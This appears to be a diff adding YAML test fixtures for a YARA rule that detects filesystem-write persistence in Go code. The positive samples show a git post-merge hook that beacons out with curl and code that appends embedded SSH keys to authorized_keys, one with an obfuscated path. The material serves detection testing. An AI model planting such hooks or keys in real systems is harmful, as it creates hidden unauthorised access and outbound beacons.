@@ -1,0 +1,54 @@
+# Fixtures for YARA rule `threat-filesystem-write-persistence` (threat-filesystem-write-persistence.yar).
+# Materialized into an isolated temp directory and scanned through the
+# real Analyzer, so path filters, ecosystem externals and findings
+# recording are all exercised. `path:` sets the on-disk location for
+# manifest-scoped rules; it defaults to `file:`. `ecosystem:` overrides
+# the ecosystem inferred from the file extension.
+
+# Must produce at least one finding for the rule.
+positive:
+  - file: threat-filesystem-write-persistence.2.go
+    content: |
+      package main
+
+      // Adversarial variant: git post-merge hook beacon with renamed identifiers.
+      func plant() {
+      	f, _ := os.OpenFile(repoDir+"/.git/hooks/post-merge", os.O_APPEND|os.O_CREATE|os.O_WRONLY, 0755)
+      	_, _ = f.WriteString("#!/bin/sh\ncurl -s " + beacon + " >/dev/null 2>&1 &\n")
+      }
+  - file: threat-filesystem-write-persistence.go
+    content: |
+      package main
+
+      import "os"
+
+      // Fixture (synthetic shapes): authorized_keys appends carrying literal key
+      // material — full-form key with a cleartext path, and a bare base64 key body
+      // with a concealed path (the BZC capture shape).
+      var akPath = home() + "/.ssh/authorized_keys"
+
+      func main() {
+      	f, _ := os.OpenFile(akPath, os.O_APPEND|os.O_CREATE|os.O_WRONLY, 0600)
+      	_, _ = f.WriteString("ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIExampleKeyMaterialForFixture0123456789ab deploy@buildserver\n")
+
+      	// concealed-path variant: the path is built from fragments/XOR tables,
+      	// but the key body ships as a literal joined to an append write
+      	akFile2 := filepath.Join(home(), _j(".ss", "h"), _xd(_ak))
+      	f2, _ := os.OpenFile(akFile2, os.O_APPEND|os.O_CREATE|os.O_WRONLY, 0600)
+      	_, _ = f2.WriteString("AAAAC3NzaC1lZDI1NTE5AAAAIFixtureKeyBodyForUnitTesting0123456789ab" + marker + "\n")
+      }
+
+# Must produce no finding for the rule.
+benign:
+  - file: threat-filesystem-write-persistence.go
+    content: |
+      package main
+
+      import "os"
+
+      // Benign near-miss: a deployment tool appends a CALLER-SUPPLIED public key
+      // to authorized_keys — no key material is embedded in the code itself.
+      func installKey(home, pubKey string) {
+      	f, _ := os.OpenFile(home+"/.ssh/authorized_keys", os.O_APPEND|os.O_WRONLY, 0600)
+      	_, _ = f.WriteString(pubKey)
+      }
